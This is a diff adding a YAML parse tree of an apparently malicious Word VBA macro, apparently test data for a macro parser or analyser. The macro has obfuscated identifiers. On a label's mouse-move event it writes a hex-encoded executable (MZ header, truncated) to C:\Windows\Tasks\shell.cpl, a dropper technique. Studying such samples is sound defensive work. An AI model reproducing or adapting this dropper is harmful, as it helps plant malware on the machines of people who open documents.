@@ -1,0 +1,717 @@
+case: 68d232aa98730e131a35bedfb8c01f478372498439a135959cfbe295f40339e4
+modules:
+- path: scripts/68d232aa98730e131a35bedfb8c01f478372498439a135959cfbe295f40339e4/NewMacros.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"NewMacros"'
+    - type: statement
+      line: 2
+      kind:
+        type: declaration
+        visibility: public
+        keyword: dim
+        declarators:
+        - name: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½
+          dimensions: null
+          with_events: false
+          new: false
+          typ: Byte
+          value: null
+    diagnostics: []
+  expressions: []
+- path: scripts/68d232aa98730e131a35bedfb8c01f478372498439a135959cfbe295f40339e4/ThisDocument.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"ThisDocument"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"1Normal.ThisDocument"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'True'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'True'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    - type: attribute
+      line: 9
+      name: VB_Control
+      value: '"Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½, 0, 0, MSForms, Label"'
+    - type: procedure
+      procedure:
+        line: 10
+        end_line: 19
+        name: Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½_MouseMove
+        kind: sub
+        visibility: public
+        is_static: false
+        parameters:
+        - name: Button
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Integer
+          default: null
+        - name: Shift
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Integer
+          default: null
+        - name: X
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Single
+          default: null
+        - name: Y
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Single
+          default: null
+        return_type: null
+        body:
+        - line: 11
+          kind:
+            type: if_block
+            condition:
+              source: (Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½.BackStyle = 0 And Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½ = 0)
+              kind:
+                type: parenthesized
+                expression:
+                  source: Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½.BackStyle = 0 And Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½ = 0
+                  kind:
+                    type: binary
+                    operator: And
+                    left:
+                      source: Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½.BackStyle = 0
+                      kind:
+                        type: binary
+                        operator: =
+                        left:
+                          source: Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½.BackStyle
+                          kind:
+                            type: member
+                            target:
+                              source: Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½
+                              kind:
+                                type: identifier
+                                name: Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½
+                            member: BackStyle
+                        right:
+                          source: '0'
+                          kind:
+                            type: literal
+                            literal: number
+                            value: '0'
+                    right:
+                      source: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½ = 0
+                      kind:
+                        type: binary
+                        operator: =
+                        left:
+                          source: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½
+                          kind:
+                            type: identifier
+                            name: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½
+                        right:
+                          source: '0'
+                          kind:
+                            type: literal
+                            literal: number
+                            value: '0'
+            then_branch:
+            - line: 12
+              kind:
+                type: assignment
+                target:
+                  source: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½
+                  kind:
+                    type: identifier
+                    name: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½
+                value:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                set: false
+                explicit_let: false
+            - line: 13
+              kind:
+                type: assignment
+                target:
+                  source: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½§½½Ñ¾½½½§½
+                  kind:
+                    type: identifier
+                    name: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½§½½Ñ¾½½½§½
+                value:
+                  source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                set: false
+                explicit_let: false
+            - line: 14
+              kind:
+                type: assignment
+                target:
+                  source: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž
+                  kind:
+                    type: identifier
+                    name: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž
+                value:
+                  source: CreateObject("Scripting.FileSystemObject")
+                  kind:
+                    type: call
+                    callee:
+                      source: CreateObject
+                      kind:
+                        type: identifier
+                        name: CreateObject
+                    args:
+                    - name: null
+                      value:
+                        source: '"Scripting.FileSystemObject"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: Scripting.FileSystemObject
+                set: true
+                explicit_let: false
+            - line: 15
+              kind:
+                type: assignment
+                target:
+                  source: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+                  kind:
+                    type: identifier
+                    name: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+                value:
+                  source: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž.CreateTextFile("C:\Windows\Tasks\shell.cpl", True)
+                  kind:
+                    type: call
+                    callee:
+                      source: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž.CreateTextFile
+                      kind:
+                        type: member
+                        target:
+                          source: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž
+                          kind:
+                            type: identifier
+                            name: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž
+                        member: CreateTextFile
+                    args:
+                    - name: null
+                      value:
+                        source: '"C:\Windows\Tasks\shell.cpl"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: C:\Windows\Tasks\shell.cpl
+                    - name: null
+                      value:
+                        source: 'True'
+                        kind:
+                          type: literal
+                          literal: boolean
+                          value: 'True'
+                set: true
+                explicit_let: false
+            - line: 16
+              kind:
+                type: assignment
+                target:
+                  source: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+                  kind:
+                    type: identifier
+                    name: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+                value:
+                  source: '"4d5a90000300000004000000ffff0000b800"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: 4d5a90000300000004000000ffff0000b800
+                set: false
+                explicit_let: false
+            - line: 17
+              kind:
+                type: with_block
+                expression:
+                  source: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+                  kind:
+                    type: identifier
+                    name: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+                body: []
+            - line: 17
+              kind:
+                type: for_block
+                control:
+                  type: counter
+                  variable: Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½
+                  start:
+                    source: '1'
+                    kind:
+                      type: literal
+                      literal: number
+                      value: '1'
+                  end:
+                    source: Len(³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½)
+                    kind:
+                      type: call
+                      callee:
+                        source: Len
+                        kind:
+                          type: identifier
+                          name: Len
+                      args:
+                      - name: null
+                        value:
+                          source: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+                          kind:
+                            type: identifier
+                            name: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+                  step:
+                    source: '2'
+                    kind:
+                      type: literal
+                      literal: number
+                      value: '2'
+                body: []
+            - line: 17
+              kind:
+                type: call
+                callee:
+                  source: .Write
+                  kind:
+                    type: with_member
+                    member: Write
+                args:
+                - source: Chr(CByte("&H" & Mid(³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½, Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½, 2)))
+                  kind:
+                    type: call
+                    callee:
+                      source: Chr
+                      kind:
+                        type: identifier
+                        name: Chr
+                    args:
+                    - name: null
+                      value:
+                        source: CByte("&H" & Mid(³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½, Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½, 2))
+                        kind:
+                          type: call
+                          callee:
+                            source: CByte
+                            kind:
+                              type: identifier
+                              name: CByte
+                          args:
+                          - name: null
+                            value:
+                              source: '"&H" & Mid(³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½, Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½, 2)'
+                              kind:
+                                type: binary
+                                operator: '&'
+                                left:
+                                  source: '"&H"'
+                                  kind:
+                                    type: literal
+                                    literal: string
+                                    value: '&H'
+                                right:
+                                  source: Mid(³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½, Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½, 2)
+                                  kind:
+                                    type: call
+                                    callee:
+                                      source: Mid
+                                      kind:
+                                        type: identifier
+                                        name: Mid
+                                    args:
+                                    - name: null
+                                      value:
+                                        source: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+                                        kind:
+                                          type: identifier
+                                          name: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+                                    - name: null
+                                      value:
+                                        source: Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½
+                                        kind:
+                                          type: identifier
+                                          name: Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½
+                                    - name: null
+                                      value:
+                                        source: '2'
+                                        kind:
+                                          type: literal
+                                          literal: number
+                                          value: '2'
+                explicit_call: false
+            - line: 17
+              kind:
+                type: label
+                name: Next
+            - line: 17
+              kind:
+                type: call
+                callee:
+                  source: End
+                  kind:
+                    type: identifier
+                    name: End
+                args:
+                - source: With
+                  kind:
+                    type: identifier
+                    name: With
+                explicit_call: false
+            - line: 17
+              kind:
+                type: call
+                callee:
+                  source: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½.Close
+                  kind:
+                    type: member
+                    target:
+                      source: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+                      kind:
+                        type: identifier
+                        name: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+                    member: Close
+                args: []
+                explicit_call: false
+            else_if_branches: []
+            else_branch: []
+    diagnostics:
+    - message: With block is missing End With
+      span: null
+    - message: For block is missing Next
+      span: null
+  expressions:
+  - line: 11
+    context: if.condition
+    expression:
+      source: (Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½.BackStyle = 0 And Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½ = 0)
+      kind:
+        type: parenthesized
+        expression:
+          source: Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½.BackStyle = 0 And Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½ = 0
+          kind:
+            type: binary
+            operator: And
+            left:
+              source: Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½.BackStyle = 0
+              kind:
+                type: binary
+                operator: =
+                left:
+                  source: Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½.BackStyle
+                  kind:
+                    type: member
+                    target:
+                      source: Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½
+                      kind:
+                        type: identifier
+                        name: Œƒ½§½™Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½Œƒ½§½Œƒ½§½
+                    member: BackStyle
+                right:
+                  source: '0'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '0'
+            right:
+              source: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½ = 0
+              kind:
+                type: binary
+                operator: =
+                left:
+                  source: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½
+                  kind:
+                    type: identifier
+                    name: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½
+                right:
+                  source: '0'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '0'
+  - line: 12
+    context: assignment.target
+    expression:
+      source: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½
+      kind:
+        type: identifier
+        name: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½
+  - line: 12
+    context: assignment.value
+    expression:
+      source: '1'
+      kind:
+        type: literal
+        literal: number
+        value: '1'
+  - line: 13
+    context: assignment.target
+    expression:
+      source: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½§½½Ñ¾½½½§½
+      kind:
+        type: identifier
+        name: Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½½½½§½½½²³³½½§½½½½§½½Ñ¾½½½§½
+  - line: 13
+    context: assignment.value
+    expression:
+      source: '1'
+      kind:
+        type: literal
+        literal: number
+        value: '1'
+  - line: 14
+    context: assignment.target
+    expression:
+      source: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž
+      kind:
+        type: identifier
+        name: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž
+  - line: 14
+    context: assignment.value
+    expression:
+      source: CreateObject("Scripting.FileSystemObject")
+      kind:
+        type: call
+        callee:
+          source: CreateObject
+          kind:
+            type: identifier
+            name: CreateObject
+        args:
+        - name: null
+          value:
+            source: '"Scripting.FileSystemObject"'
+            kind:
+              type: literal
+              literal: string
+              value: Scripting.FileSystemObject
+  - line: 15
+    context: assignment.target
+    expression:
+      source: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+      kind:
+        type: identifier
+        name: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+  - line: 15
+    context: assignment.value
+    expression:
+      source: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž.CreateTextFile("C:\Windows\Tasks\shell.cpl", True)
+      kind:
+        type: call
+        callee:
+          source: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž.CreateTextFile
+          kind:
+            type: member
+            target:
+              source: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž
+              kind:
+                type: identifier
+                name: Œƒ½§½½½½½§½½Ñ¾½½½§½½½½½½§½½™½½½§½½½²³³½½§½½½½½§½½½½½§½½¢½½½§½½½½½§½½½¾½½©§½½½½½§½½½½½§½½½½Ž
+            member: CreateTextFile
+        args:
+        - name: null
+          value:
+            source: '"C:\Windows\Tasks\shell.cpl"'
+            kind:
+              type: literal
+              literal: string
+              value: C:\Windows\Tasks\shell.cpl
+        - name: null
+          value:
+            source: 'True'
+            kind:
+              type: literal
+              literal: boolean
+              value: 'True'
+  - line: 16
+    context: assignment.target
+    expression:
+      source: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+      kind:
+        type: identifier
+        name: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+  - line: 16
+    context: assignment.value
+    expression:
+      source: '"4d5a90000300000004000000ffff0000b800"'
+      kind:
+        type: literal
+        literal: string
+        value: 4d5a90000300000004000000ffff0000b800
+  - line: 17
+    context: with.expression
+    expression:
+      source: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+      kind:
+        type: identifier
+        name: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+  - line: 17
+    context: for.start
+    expression:
+      source: '1'
+      kind:
+        type: literal
+        literal: number
+        value: '1'
+  - line: 17
+    context: for.end
+    expression:
+      source: Len(³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½)
+      kind:
+        type: call
+        callee:
+          source: Len
+          kind:
+            type: identifier
+            name: Len
+        args:
+        - name: null
+          value:
+            source: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+            kind:
+              type: identifier
+              name: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+  - line: 17
+    context: for.step
+    expression:
+      source: '2'
+      kind:
+        type: literal
+        literal: number
+        value: '2'
+  - line: 17
+    context: call.callee
+    expression:
+      source: .Write
+      kind:
+        type: with_member
+        member: Write
+  - line: 17
+    context: call.arg
+    expression:
+      source: Chr(CByte("&H" & Mid(³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½, Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½, 2)))
+      kind:
+        type: call
+        callee:
+          source: Chr
+          kind:
+            type: identifier
+            name: Chr
+        args:
+        - name: null
+          value:
+            source: CByte("&H" & Mid(³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½, Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½, 2))
+            kind:
+              type: call
+              callee:
+                source: CByte
+                kind:
+                  type: identifier
+                  name: CByte
+              args:
+              - name: null
+                value:
+                  source: '"&H" & Mid(³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½, Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½, 2)'
+                  kind:
+                    type: binary
+                    operator: '&'
+                    left:
+                      source: '"&H"'
+                      kind:
+                        type: literal
+                        literal: string
+                        value: '&H'
+                    right:
+                      source: Mid(³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½, Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½, 2)
+                      kind:
+                        type: call
+                        callee:
+                          source: Mid
+                          kind:
+                            type: identifier
+                            name: Mid
+                        args:
+                        - name: null
+                          value:
